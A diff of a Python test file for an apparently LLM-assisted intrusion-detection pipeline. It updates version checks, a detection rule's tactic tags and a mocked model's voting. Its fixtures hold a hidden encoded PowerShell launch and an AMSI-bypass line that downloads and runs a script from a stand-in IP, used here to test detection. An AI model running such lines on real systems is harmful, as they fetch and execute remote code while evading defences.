@@ -40,9 +40,9 @@ def _b64_utf16le(script: str) -> str:
 
 class TestV13Features(unittest.TestCase):
     def test_v13_version_contract(self) -> None:
-        self.assertEqual(DEFAULT_ANALYZER, "aptagent_v15")
+        self.assertEqual(DEFAULT_ANALYZER, "aptagent_v16")
         cfg = PipelineConfig.load()
-        self.assertEqual(cfg.analyzer, "aptagent_v15")
+        self.assertEqual(cfg.analyzer, "aptagent_v16")
 
     def test_v13_core_witness_recall_and_container_isolation(self) -> None:
         graph = ScenarioEntityGraph("v13-witness")
@@ -286,8 +286,9 @@ class TestV13Features(unittest.TestCase):
             command_line=f"powershell.exe -w hidden -ExecutionPolicy Bypass -enc {enc_exec}",
         )
         hits_exec = evaluate_universal_rules(ev_exec)
-        self.assertTrue(any(h.rule_id == "EXEC_PS_ENCODED" for h in hits_exec))
-        self.assertFalse(any("TA0005" in h.tactics for h in hits_exec))
+        self.assertTrue(
+            any(h.rule_id == "EXEC_PS_ENCODED" and h.tactics == ("TA0002", "TA0005") for h in hits_exec)
+        )
 
         enc_amsi = _b64_utf16le("[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils'); IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/b.ps1')")
         ev_amsi = NormalizedEvent(
@@ -487,14 +488,19 @@ class TestV13Features(unittest.TestCase):
                 budget = BudgetTracker(max_budget_cny=5.0, total_time_limit_seconds=600.0)
                 client = OpenAICompatClient(base_url="http://localhost:9999/v1", api_key="k", budget=budget)
                 super().__init__(client=client, config=cfg, available_models=["deepseek-v4.1-flash", "glm-5.3"])
+                self._vote_calls = 0
 
             def call_structured(self, **kwargs):
+                with self._lock:
+                    self._vote_calls += 1
+                    vote_idx = self._vote_calls
+                clusters = ["C001", "C002"] if vote_idx == 1 else ["C001"]
                 return StructuredCallResult(
                     ok=True,
                     data={
                         "action": "finalize",
                         "verdict": "attack",
-                        "confirmed_clusters": ["C001"],
+                        "confirmed_clusters": clusters,
                         "exclude_event_aliases": [basket.register_event("p_login")],
                         "exclude_group_ids": ["G1"],
                     },
